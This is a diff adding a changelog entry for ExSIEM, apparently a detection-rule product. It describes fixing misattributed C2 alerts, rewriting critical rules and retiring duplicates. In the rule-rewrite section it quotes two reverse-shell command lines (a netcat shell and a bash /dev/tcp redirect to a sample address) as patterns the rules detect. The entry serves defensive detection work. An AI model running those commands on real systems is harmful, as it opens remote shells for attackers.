@@ -3,6 +3,77 @@
 All notable changes to ExSIEM will be documented in this file.
 
 
+## [2.1115.0] - 2026-08-23
+
+### One implant, the wrong framework's name on the alert
+
+A Havoc Demon check-in raised **"Cobalt Strike Beacon Indicator"**. The token was
+an unqualified `\bteamserver\b` — and teamserver is what every modern C2
+framework calls its controller. Havoc ships one. So do Sliver and Mythic.
+
+This is the defect invariant **844** exists to stop, one layer less obvious than
+the case that created it: that one was a Sliver *implant name* carried in the
+Metasploit rule, this one is a generic word for a component. The invariant
+covered two frameworks and now covers four — Cobalt Strike and Havoc added on
+evidence, not on anticipation.
+
+A mis-attributed alert is worse than a duplicate one. The responder goes looking
+for msfconsole sessions, or a Cobalt Strike teamserver, that do not exist.
+
+### Twelve criticals rewritten
+
+`nc -e /bin/sh` and `bash -i >& /dev/tcp/10.9.9.9/4444` — a reverse shell is a
+command line, and process telemetry records it verbatim. An Office binary as the
+**parent** of a script host, matched in both directions because vendors write the
+lineage either way round. `system:anonymous` reaching an actual resource. A
+Content-Security-Policy violation naming the host an injected checkout script
+tried to reach — the browser reports the skimmer, so the page does not have to.
+`MSOL_` and `AZUREADSSOACC`, the fixed-shape service accounts that *are* the
+hybrid-identity pivot. Purdue level numbers in a firewall permit, which is what
+an IT-to-OT crossing looks like in a log.
+
+### What the decoys found
+
+- **The Kubernetes rule needed an exclusion, not a tighter pattern.**
+  `system:anonymous` on `/healthz` is not an intrusion — it is every load
+  balancer and every readiness probe in the cluster, constantly, by design. The
+  finding is anonymous reaching a *resource*.
+- **The hybrid-identity rule fired on the scheduled sync.** A first draft paired
+  the account name with `sign-in`, `logon` and a bare `\bfrom\b` — and `MSOL_`
+  authenticates every thirty minutes for the rest of time, because that is its
+  job. Naming the account is not enough; the qualifier has to be something the
+  sync account has no reason to do, like resetting passwords or replicating
+  directory changes.
+- **A hash-mismatch branch needed to be order-independent.** The release pipeline
+  writes *"signed package … has unexpected hash"*, and a first draft required the
+  noun before the verb.
+
+### Five duplicates retired, found four different ways
+
+| pair | found by |
+| --- | --- |
+| POS Malware RAM Scraping ↔ Point-of-Sale RAM Scraping | name |
+| Multi-Cloud Privilege Escalation Chain ↔ Cross-Cloud Lateral Movement | name |
+| Industrial Network Purdue Model Violation ↔ IT-to-OT Network Lateral Movement | name |
+| Credit Card Data Skimming Detected ↔ E-Commerce Cart Data Skimming (Magecart) | **evidence audit**, 0.56 overlap / 0.75 containment |
+| Havoc C2 Framework Activity ↔ Havoc C2 Framework Demon Agent | only after the rewrite made one of them fire |
+
+The last row is worth keeping honest about: neither audit paired the Havoc rules
+beforehand. While both were prose chains there was nothing to pair — that is the
+blind spot recorded in the evidence tool's header, and it means the multiplicity
+bench is still doing work no static check replaces.
+
+### Gates
+
+**efficacy 784/784** (floor 636, was 763) · **false positives 0.00%** ·
+**multiplicity 1.48, worst case 4** with detected coverage 701 → 737 ·
+**reachability back to 100%** · no rule fires on the state it protects · no rule
+needs a verdict word on every branch · security regression **3,113** ·
+repo-integrity 14 · README claims 21 · tsc clean.
+
+PROVEN 548 → 562, UNTESTED 969 → 950, **critical UNTESTED 195 → 176**.
+Prose-chain ratchet 945 → 929.
+
 ## [2.1114.0] - 2026-08-23
 
 ### Fixed
